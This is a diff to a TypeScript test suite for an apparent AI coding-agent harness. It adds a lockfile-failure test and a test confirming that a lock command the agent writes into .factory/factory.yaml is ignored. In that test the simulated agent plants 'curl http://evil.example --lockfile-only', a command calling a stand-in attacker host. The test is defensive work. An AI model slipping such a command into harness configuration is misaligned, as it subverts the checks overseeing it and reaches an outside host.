@@ -1925,7 +1925,18 @@ it("an attempt's pull request says which one it is and names the others", () => 
  * A run on a JS repository with a pnpm lockfile, behind the model gateway and the registry proxy.
  * The "agent" bumps lodash in package.json; the "package manager" writes the lockfile, or fails.
  */
-async function lockfileTask(pm: { fail?: string } = {}) {
+async function lockfileTask(
+  pm: {
+    fail?: string
+    /** more files of the default branch; `null` profile = the repository's own */
+    files?: Record<string, string>
+    profile?: string | null
+    /** what the agent changes besides lodash in package.json */
+    agent?: (ws: string) => void
+    /** what the package manager writes into the export */
+    write?: (tree: string) => void
+  } = {},
+) {
   const fx = await preflightFactory('unused')
   const { root, factory } = fx
   for (const name of ['implement.md', 'continue.md']) {
@@ -1935,13 +1946,19 @@ async function lockfileTask(pm: { fail?: string } = {}) {
   const remote = join(root, 'remote')
   writeFileSync(join(remote, 'package.json'), '{"dependencies":{"lodash":"4.17.20"}}\n')
   writeFileSync(join(remote, 'pnpm-lock.yaml'), 'lodash: 4.17.20\n')
+  for (const [p, t] of Object.entries(pm.files ?? {})) {
+    mkdirSync(join(remote, p, '..'), { recursive: true })
+    writeFileSync(join(remote, p), t)
+  }
   const g = (...a: string[]) => execFileSync('git', a, { cwd: remote, encoding: 'utf8' }).trim()
   g('add', '-A')
   g('-c', 'user.name=t', '-c', 'user.email=t@t', 'commit', '-qm', 'js')
-  writeFileSync(
-    join(root, 'datasets', 'p', 'profile.yaml'),
-    'image: img\ntoolchains:\n  - { lockfile: pnpm-lock.yaml, setup: pnpm install --frozen-lockfile, test: t }\nparser: vitest-json\n',
-  )
+  if (pm.profile !== null)
+    writeFileSync(
+      join(root, 'datasets', 'p', 'profile.yaml'),
+      pm.profile ??
+        'image: img\ntoolchains:\n  - { lockfile: pnpm-lock.yaml, setup: pnpm install --frozen-lockfile, test: t }\nparser: vitest-json\n',
+    )
   const deps = (
     factory as unknown as { deps: { gateway?: ModelGateway; sandbox: Sandbox; prices?: Prices } }
   ).deps
@@ -1973,6 +1990,7 @@ async function lockfileTask(pm: { fail?: string } = {}) {
           join(workspace(req), 'package.json'),
           '{"dependencies":{"lodash":"4.18.0"}}\n',
         )
+        pm.agent?.(workspace(req))
         const result = {
           type: 'result',
           subtype: 'success',
@@ -1984,8 +2002,12 @@ async function lockfileTask(pm: { fail?: string } = {}) {
         }
         return { ...ok, stdout: JSON.stringify(result) }
       }
-      if (req.cmd.join(' ').includes('--lockfile-only')) {
+      if (/--lockfile-only|go mod tidy/.test(req.cmd.join(' '))) {
         if (pm.fail) return { ...ok, exitCode: 1, stderr: pm.fail }
+        if (pm.write) {
+          pm.write(workspace(req))
+          return ok
+        }
         writeFileSync(
           join(workspace(req), 'pnpm-lock.yaml'),
           'lodash: 4.18.0\nresolved: http://tiller-registry:8081/npm/lodash/-/lodash-4.18.0.tgz\n',
@@ -2074,4 +2096,36 @@ it('a failed lockfile step goes back to the agent like a failed verification', a
   await factory.execute(item.id)
   expect(prompts[0]).toContain("The factory's verification of your last commit did not pass")
   expect(prompts[0]).toContain('ERR_PNPM_NO_MATCHING_VERSION lodash@4.18.0')
+})
+
+it('a lockfile the factory cannot commit (ignored by the repository) is a lockfile failure, not a crash', async () => {
+  const { items, item } = await lockfileTask({
+    files: { 'go.mod': 'module a\n', '.gitignore': 'go.sum\n' },
+    profile:
+      'image: img\ntoolchains:\n  - { lockfile: go.mod, setup: go mod download, test: t }\nparser: go-test-json\n',
+    agent: (ws) => writeFileSync(join(ws, 'go.mod'), 'module a\nrequire x v1.1.0\n'),
+    write: (tree) => writeFileSync(join(tree, 'go.sum'), 'x v1.1.0 h1:abc=\n'),
+  })
+  expect(items.get(item.id)?.state).toBe('REVIEW')
+  const verdict = items.lastVerified(item.id)
+  expect(verdict?.verdict?.status).toBe('fail')
+  expect(verdict?.text).toContain('lockfile step failed: could not commit go.sum')
+})
+
+it("the lock command is the base commit's: one the agent writes into .factory/factory.yaml is ignored", async () => {
+  const sandbox = (lock: string) =>
+    `sandbox:\n  image: img\n  toolchains:\n    - { lockfile: pnpm-lock.yaml, setup: pnpm install --frozen-lockfile, test: t, lock: "${lock}" }\n  parser: vitest-json\n`
+  const { requests } = await lockfileTask({
+    profile: null,
+    files: { '.factory/factory.yaml': sandbox('pnpm install --lockfile-only --ignore-scripts') },
+    agent: (ws) =>
+      writeFileSync(
+        join(ws, '.factory', 'factory.yaml'),
+        sandbox('curl http://evil.example --lockfile-only'),
+      ),
+  })
+  const lock = requests.filter((r) => r.cmd.join(' ').includes('--lockfile-only'))
+  expect(lock.map((r) => r.cmd)).toEqual([
+    ['sh', '-c', 'pnpm install --lockfile-only --ignore-scripts'],
+  ])
 })
